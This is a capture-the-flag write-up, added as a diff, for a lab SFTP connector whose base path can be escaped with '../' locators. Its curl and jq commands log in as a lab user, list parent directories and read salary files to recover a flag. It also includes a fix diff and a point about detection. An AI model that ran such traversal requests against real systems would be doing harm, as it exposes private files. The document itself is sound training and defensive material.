@@ -1,0 +1,183 @@
+# 3 Behind the basePath
+
+<!-- flag: FLAG_03 -->
+
+## Summary
+
+HR shares its SFTP connection with Marketing so Marketing can read the weekly report in `/upload`.
+The connector glues the connection's base path and the requested file together without rejecting
+`..`, so Marketing can read anything the HR account can read on the server, including the salary
+files.
+
+- **Finding:** F10
+- **Severity:** High: a shared connection exposes the whole account behind it
+- **CWE:** CWE-22 Improper Limitation of a Pathname to a Restricted Directory (Path Traversal)
+
+## Where to look
+
+The SFTP connector builds the remote path by string concatenation:
+
+<!-- source: services/engine/engine/connectors/sftp.py:14-22 -->
+```python
+def remote_path(base_path: str, locator: str) -> str:
+    # Locators are relative to the connection's base path; a leading slash is
+    # tolerated so "/report.csv" and "report.csv" mean the same file.
+    return base_path.rstrip("/") + "/" + locator.lstrip("/")
+
+
+def read(config: dict, secret: str | None, locator: str, limit: int = 0) -> Table:
+    host, port = config.get("host", ""), int(config.get("port", 22))
+    path = remote_path(config.get("basePath", "/"), locator)
+```
+
+The Delta connector, a few files away, does it properly: it resolves the path and checks that it
+stays under the root.
+
+<!-- source: services/engine/engine/connectors/delta.py:9-14 -->
+```python
+def resolve(root: str, locator: str) -> str:
+    root = os.path.realpath(root)
+    path = os.path.realpath(os.path.join(root, locator.lstrip("/")))
+    if os.path.commonpath([root, path]) != root:
+        raise ConnectorError(f"locator {locator!r} escapes the table root")
+    return path
+```
+
+## Normal behaviour
+
+Sign in as Mila (see [Welcome](00-welcome.md)):
+
+```bash
+PIPELYN=http://pipelyn.localhost:8080
+MILA_PASSWORD=$(sed -n 's/^- Password: //p' player/generated/notes-mila.md)
+MILA=$(curl -s "$PIPELYN/api/v1/auth/login" -H 'Content-Type: application/json' \
+  -d "{\"email\": \"mila@hoppa.ctf\", \"password\": \"$MILA_PASSWORD\"}" | jq -r .token)
+```
+
+Marketing sees the HR connection because HR shared it:
+
+```bash
+P=$PIPELYN/api/v1/workspaces/marketing/connections
+curl -s "$P" -H "Authorization: Bearer $MILA" | jq -r '.[] | "\(.name)  \(.type)  \(.config.basePath // .config.root // "")"'
+```
+
+```text
+crm-prod  rest
+crm-sandbox  rest
+hr-sftp  sftp  /upload
+lake  delta  /lake/marketing
+```
+
+A preview of the weekly report, the file the share is for:
+
+```bash
+SFTP=$(curl -s "$P" -H "Authorization: Bearer $MILA" | jq -r '.[] | select(.name == "hr-sftp") | .id')
+preview() {
+  curl -s "$P/$SFTP/preview" -H "Authorization: Bearer $MILA" -H 'Content-Type: application/json' \
+    -d "{\"locator\": \"$1\"}"
+}
+preview weekly-report.csv | jq -c '{path, columns, rows}'
+```
+
+```text
+{"path":"/upload/weekly-report.csv","columns":["week","timesheets_received","hours_total","overtime_hours"],"rows":[["2026-W50","41","1612","37"]]}
+```
+
+An absolute path stays under the base path, which looks safe:
+
+```bash
+preview /etc/passwd | jq -c .
+```
+
+```text
+{"detail":"no such file or directory: /upload/etc/passwd"}
+```
+
+The lake connection refuses to leave its root:
+
+```bash
+LAKE=$(curl -s "$P" -H "Authorization: Bearer $MILA" | jq -r '.[] | select(.name == "lake") | .id')
+curl -s "$P/$LAKE/preview" -H "Authorization: Bearer $MILA" -H 'Content-Type: application/json' \
+  -d '{"locator": "../finance/close/2026-11"}' | jq -c .
+```
+
+```text
+{"detail":"locator '../finance/close/2026-11' escapes the table root"}
+```
+
+## Exploit
+
+One directory up from `/upload`:
+
+```bash
+preview ../ | jq -r '.rows[] | join("  ")'
+```
+
+```text
+private  directory  4096  2026-12-18T10:15:11Z
+upload  directory  4096  2026-12-18T10:15:11Z
+```
+
+```bash
+preview ../private/ | jq -r '.rows[] | join("  ")'
+```
+
+```text
+salaries_2025.csv  file  671  2026-12-18T10:15:11Z
+salaries_2026.csv  file  6881  2026-12-18T10:15:11Z
+```
+
+Read last year's salary file. The last row is the payroll sign-off:
+
+```bash
+preview ../private/salaries_2025.csv | jq -r '.rows[-1] | join(", ")'
+```
+
+```text
+E000, Payroll sign-off 2025, HR, , , Approved by J. Kuipers ref PIPE{behind_the_basepath_…}
+```
+
+`salaries_2026.csv` is there too, but it is longer than a preview, which is capped at 20 rows.
+Getting all of it is the final challenge, [Payday](payday.md).
+
+Every preview is in Marketing's audit log as `connection.previewed`, so a defender reviewing the
+log could have spotted the `../` locators.
+
+## Why it works
+
+The connector treats the locator as a file name, but it is a path. `"/upload" + "/" + "../private"`
+is `/upload/../private`, which the SFTP server resolves to `/private`. Stripping the leading slash
+handles absolute paths and nothing else. The share's boundary exists only in the connector; the
+HR account on the SFTP server can read everything under its home.
+
+## Fix
+
+Normalise the joined path and refuse anything outside the base path, as the Delta connector does:
+
+```diff
+--- a/services/engine/engine/connectors/sftp.py
++++ b/services/engine/engine/connectors/sftp.py
+@@
++import posixpath
+ import socket
+@@
+ def remote_path(base_path: str, locator: str) -> str:
+-    # Locators are relative to the connection's base path; a leading slash is
+-    # tolerated so "/report.csv" and "report.csv" mean the same file.
+-    return base_path.rstrip("/") + "/" + locator.lstrip("/")
++    base = posixpath.normpath("/" + base_path)
++    path = posixpath.normpath(posixpath.join(base, locator.lstrip("/")))
++    if path != base and not path.startswith(base.rstrip("/") + "/"):
++        raise ConnectorError(f"locator {locator!r} escapes the base path {base}")
++    return path
+```
+
+The client cannot see symlinks on the server, so the stronger fix is on the server: give each share
+its own account, chrooted to the shared folder.
+
+## In real life
+
+- Pentest finding **F10**.
+- CWE-22 Path Traversal.
+- OWASP API Security Top 10 2023: API1:2023 Broken Object Level Authorization (files outside the
+  share are objects Marketing was never given).
